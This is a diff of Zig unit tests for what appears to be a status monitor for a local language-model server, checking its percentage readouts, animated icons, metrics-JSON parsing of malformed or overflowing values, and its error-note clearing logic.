+    try expectReadout("READ", "99%", .{ .link = .up, .prefilling = true, .read = readOf(.{ .total = 1000, .cache = 0, .processed = 996, .time_ms = 1 }) });
+    try expectReadout("READ", "100%", at(100));
+    try expectReadout("READ", "0%", .{ .link = .up, .prefilling = true, .read = readOf(.{ .total = 9000, .cache = 0, .processed = 0, .time_ms = 0 }) });
+    try expectReadout("READ", "\u{2026}", .{ .link = .up, .prefilling = true, .last = 9 });
+    // A prompt read beside a reply that generates shows, as the filling fish does.
+    try expectReadout("READ", "12%", .{ .link = .up, .decoding = true, .live = 42.66, .prefilling = true, .read = at(12).read });
+}
+
+test "readout: a read polled again with no new report shows the same percentage" {
+    var t: Tracker = .{};
+    t.observe(10_000, .{ .link = .up, .prefilling = true, .read = readOf(.{ .total = 16384, .cache = 0, .processed = 4096, .time_ms = 4000 }) });
+    try expectReadout("READ", "25%", t.view(.up));
+    try expectReadout("READ", "25%", t.view(.up));
+    t.observe(14_000, .{ .link = .up, .prefilling = true, .read = readOf(.{ .total = 16384, .cache = 0, .processed = 4096, .time_ms = 4000 }) });
+    try expectReadout("READ", "25%", t.view(.up));
+}
+
+test "readout: every caption and value fits its six characters" {
+    var b: [2 * readout_max + 8]u8 = undefined;
+    const reads = [_]?Read{ null, .{ .fraction = 1, .percent = 100 }, .{ .fraction = 0, .percent = 0 } };
+    for ([_]Link{ .offline, .unauthorized, .metrics_off, .silent, .up }) |link| for (reads) |rd| for ([_]?f64{ null, 9999.4, 0.04 }) |live| {
+        const r = readout(&b, .{ .link = link, .decoding = live != null, .live = live, .prefilling = rd != null, .read = rd, .update_waiting = true });
+        try std.testing.expect(try std.unicode.utf8CountCodepoints(r.caption) <= readout_max);
+        try std.testing.expect(try std.unicode.utf8CountCodepoints(r.value) <= readout_max);
+    };
+}
+
+test "the reading icon: green fills the ready fish up to the step read, and each step fills more" {
+    const svg = @embedFile("icon-online.svg");
+    var buf: [4096]u8 = undefined;
+    try std.testing.expectEqual(@as(usize, 0), readingStep(0));
+    try std.testing.expectEqual(@as(usize, reading_steps), readingStep(1));
+    try std.testing.expectEqual(@as(usize, reading_steps / 2), readingStep(0.5));
+    // A step is what has been read: 49.9% is not yet the half step.
+    try std.testing.expectEqual(@as(usize, reading_steps / 2 - 1), readingStep(0.499));
+    var prev: f32 = -1;
+    for (0..reading_steps + 1) |i| {
+        const frame = try readingSvg(&buf, svg, i);
+        try std.testing.expect(std.mem.indexOf(u8, frame, "url(#fish)") == null);
+        try std.testing.expect(std.mem.indexOf(u8, frame, "url(#read)") != null);
+        try std.testing.expect(std.mem.indexOf(u8, frame, "#ffe6d8") == null);
+        try std.testing.expect(std.mem.indexOf(u8, frame, "#39ff6a") != null);
+        const at = readingEdge(i);
+        try std.testing.expect(at > prev and at >= 0 and at <= 1);
+        prev = at;
+    }
+    try std.testing.expectError(error.ReadingIconChanged, readingSvg(&buf, @embedFile("icon-loading.svg"), 3));
+}
+
+test "the generating icon: the ready sushi with its slot lit, then dim, at a steady beat" {
+    const svg = @embedFile("icon-online.svg");
+    var buf: [4096]u8 = undefined;
+    try std.testing.expectEqualStrings(svg, try generatingSvg(&buf, svg, true));
+    const dim = try generatingSvg(&buf, svg, false);
+    try std.testing.expect(std.mem.indexOf(u8, dim, "#39ff6a") == null);
+    try std.testing.expect(std.mem.indexOf(u8, dim, "#1c6b30") != null);
+    try std.testing.expect(generating_blink_s >= 0.3 and generating_blink_s <= 1.0);
+    try std.testing.expectError(error.ReadyIconChanged, generatingSvg(&buf, "<svg/>", false));
+}
+
+test "reading: a prefill object whose numbers are not whole and non-negative is no read, and the rest of the answer reads" {
+    var arena = std.heap.ArenaAllocator.init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+    const bodies = [_][]const u8{
+        "{\"total\":-1,\"cache\":0,\"processed\":5,\"time_ms\":10}",
+        "{\"total\":100,\"cache\":0,\"processed\":50,\"time_ms\":-3}",
+        "[]",
+        "\"half\"",
+        "{\"total\":18446744073709551616,\"cache\":0,\"processed\":5,\"time_ms\":10}",
+        "{\"total\":\"100\",\"cache\":0,\"processed\":50,\"time_ms\":10}",
+        "{}",
+        "{\"total\":0,\"cache\":0,\"processed\":0,\"time_ms\":0}",
+    };
+    for (bodies) |p| {
+        const body = try std.fmt.allocPrint(a, "{{\"gauges\":{{\"memory_mb\":512}},\"sessions\":[{{\"request_id\":1,\"phase\":\"prefill\",\"prefill\":{s}}},{{\"request_id\":2,\"phase\":\"decode\",\"generated_tokens\":7}}]}}", .{p});
+        const s = try parseMetrics(a, body);
+        errdefer std.debug.print("body: {s}\n", .{p});
+        try std.testing.expectEqual(Link.up, s.link);
+        try std.testing.expect(s.prefilling);
+        try std.testing.expectEqual(@as(?Read, null), s.read);
+        try std.testing.expectEqual(@as(usize, 1), s.decoding.len);
+        try std.testing.expectEqual(@as(?u64, 512), s.mem_mb);
+    }
+    // A fractional count of milliseconds is a count all the same.
+    const frac = try parseMetrics(a, "{\"sessions\":[{\"request_id\":1,\"phase\":\"prefill\",\"prefill\":{\"total\":64530,\"cache\":0,\"processed\":39412,\"time_ms\":20000.5}}]}");
+    try std.testing.expectEqual(@as(u8, 61), frac.read.?.percent);
+}
+
+test "metrics: an answer the client cannot read is a server that answers with nothing shown, never one that is offline" {
+    try std.testing.expectEqual(@as(?Read, null), unreadable(.up).read);
+    try std.testing.expect(!unreadable(.up).prefilling);
+    try std.testing.expectEqual(Link.up, unreadable(.up).link);
+}
+
+test "metrics and header: out-of-range history floats and non-finite/huge rates are skipped cleanly" {
+    var arena = std.heap.ArenaAllocator.init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+
+    // Out-of-range JSON floats in history.samples (outside i64 / u64) must be skipped rather than overflowing @intFromFloat.
+    const hist_body =
+        \\{"history":{"fields":["t_ms","gen_tokens"],"samples":[[1e20,10],[-1e20,10],[1000,1e20],[2000,1e309],[3000,42]]}}
+    ;
+    const s = try parseMetrics(a, hist_body);
+    try std.testing.expectEqual(@as(usize, 1), s.hist.len);
+    try std.testing.expectEqual(@as(i64, 3000), s.hist[0].t_ms);
+    try std.testing.expectEqual(@as(u64, 42), s.hist[0].gen);
+
+    // Subnormal prefill_seconds/decode_seconds that overflow to +inf must not overwrite speeds with inf.
+    const inf_body =
+        \\{"requests":[
+        \\  {"t_ms":100,"prompt_tokens":100,"cached_tokens":0,"outcome":"ok","prefill_seconds":1.0,"generated_tokens":50,"decode_seconds":2.0},
+        \\  {"t_ms":200,"prompt_tokens":100,"cached_tokens":0,"outcome":"ok","prefill_seconds":1e-320,"generated_tokens":50,"decode_seconds":1e-320}
+        \\]}
+    ;
+    const inf_s = try parseMetrics(a, inf_body);
+    try std.testing.expectEqual(@as(?f64, 100.0), inf_s.finished_prefill_tps);
+    try std.testing.expectEqual(@as(?f64, 25.0), inf_s.finished_tps);
+
+    // buildHeader must not crash or emit saturated garbage when last_prefill is non-finite, negative, or >= 2^64.
+    for ([_]f64{ 1e20, std.math.inf(f64), -5.0, std.math.nan(f64) }) |bad| {
+        const h = try buildHeader(a, .{ .link = .up, .port = 12345, .model = "m", .last_prefill = bad });
+        try std.testing.expectEqualStrings(dash, h.stats[1].value);
+    }
+}
+
+test "fitNote: short cap or tight buffer never writes past cap or buf.len" {
+    var big: [16]u8 = undefined;
+    const r2 = fitNote(&big, "abcdef", 2);
+    try std.testing.expectEqualStrings("ab", r2);
+    try std.testing.expectEqualStrings("", fitNote(&big, "abcdef", 0));
+    // Multibyte UTF-8 ("—" is 3 bytes) with cap 2 must back off to empty valid UTF-8.
+    try std.testing.expectEqualStrings("", fitNote(&big, "\u{2014}abc", 2));
+
+    // Tight output slice (len 2) with sentinel byte immediately after must not write OOB.
+    var guarded: [8]u8 = @splat(0xAA);
+    const r_tight = fitNote(guarded[0..2], "abcdef", 46);
+    try std.testing.expectEqualStrings("ab", r_tight);
+    try std.testing.expectEqual(@as(u8, 0xAA), guarded[2]);
+}
+
+test "tracker: a backward wall-clock jump resets the baseline instead of freezing live speed" {
+    var tr: Tracker = .{};
+    const r1 = [_]Row{.{ .request_id = 1, .generated = 10 }};
+    const r2 = [_]Row{.{ .request_id = 1, .generated = 20 }};
+    const r3 = [_]Row{.{ .request_id = 1, .generated = 30 }};
+    const r4 = [_]Row{.{ .request_id = 1, .generated = 50 }};
+    tr.observe(10_000, .{ .link = .up, .decoding = &r1 });
+    tr.observe(11_000, .{ .link = .up, .decoding = &r2 });
+    try std.testing.expectEqual(@as(?f64, 10.0), tr.live);
+    // Wall clock jumps backward by 5 s: baseline must reset to 5_000 instead of staying stuck at 11_000.
+    tr.observe(5_000, .{ .link = .up, .decoding = &r3 });
+    try std.testing.expectEqual(@as(?f64, null), tr.live);
+    tr.observe(6_000, .{ .link = .up, .decoding = &r4 });
+    try std.testing.expectEqual(@as(?f64, 20.0), tr.live);
+}
+
+test "model load/unload error notes clear once a new op starts or the port's model state resolves" {
+    // Failed load stays while the port is up with no model and not loading, or on a different port.
+    try std.testing.expect(!modelStateClearsNote(.model_load, 12345, 12345, .up, false, false));
+    try std.testing.expect(!modelStateClearsNote(.model_load, 12345, 12346, .up, true, true));
+    // Clears when that port starts loading (e.g. from Web UI or Load button), loads a model, or goes offline.
+    try std.testing.expect(modelStateClearsNote(.model_load, 12345, 12345, .up, true, false));
+    try std.testing.expect(modelStateClearsNote(.model_load, 12345, 12345, .up, false, true));
+    try std.testing.expect(modelStateClearsNote(.model_load, 12345, 12345, .offline, false, false));
+
+    // Failed unload stays while the model is still loaded or when the server is not answering (.silent/.unauthorized);
+    // clears once answering (.up/.metrics_off) with no model, or offline.
+    try std.testing.expect(!modelStateClearsNote(.model_unload, 12345, 12345, .up, false, true));
+    try std.testing.expect(!modelStateClearsNote(.model_unload, 12345, 12345, .silent, false, false));
+    try std.testing.expect(!modelStateClearsNote(.model_unload, 12345, 12345, .unauthorized, false, false));
+    try std.testing.expect(modelStateClearsNote(.model_unload, 12345, 12345, .up, false, false));
+    try std.testing.expect(modelStateClearsNote(.model_unload, 12345, 12345, .metrics_off, false, false));
+    try std.testing.expect(modelStateClearsNote(.model_unload, 12345, 12345, .offline, false, true));
+    try std.testing.expect(modelStateClearsNote(.model_load, 12345, 12345, .metrics_off, false, true));
+    try std.testing.expect(!modelStateClearsNote(.model_load, 12345, 12345, .silent, true, true));
+
+    // Server and update notes are untouched by model state or model ops.
+    try std.testing.expect(!modelStateClearsNote(.server, 12345, 12345, .up, true, true));
+    try std.testing.expect(!modelStateClearsNote(.update, 12345, 12345, .up, true, true));
+    try std.testing.expect(modelOpClearsNote(.model_load, 12345, 12345));
+    try std.testing.expect(modelOpClearsNote(.model_unload, 12345, 12345));
+    try std.testing.expect(!modelOpClearsNote(.model_load, 12345, 12346));
+    try std.testing.expect(!modelOpClearsNote(.server, 12345, 12345));
+    try std.testing.expect(!checkReplacesNote(.model_load));
+    try std.testing.expect(!recoveryClearsNote(.model_load, 12345, 12345));
+}
+
+test "tracker: saturates u64 token deltas across decode sessions without overflow" {
+    var arena: std.heap.ArenaAllocator = .init(std.testing.allocator);
+    defer arena.deinit();
+    const a = arena.allocator();
+
+    const body1 =
+        \\{"sessions":[{"request_id":1,"phase":"decode","generated_tokens":0},{"request_id":2,"phase":"decode","generated_tokens":0}]}
+    ;
+    const body2 =
+        \\{"sessions":[{"request_id":1,"phase":"decode","generated_tokens":10000000000000000000},{"request_id":2,"phase":"decode","generated_tokens":10000000000000000000}]}
+    ;
+    const s1 = try parseMetrics(a, body1);
+    const s2 = try parseMetrics(a, body2);
+
+    var tr: Tracker = .{};
+    tr.observe(1000, s1);
+    tr.observe(2000, s2);
+    try std.testing.expect(tr.live != null and std.math.isFinite(tr.live.?));
 }
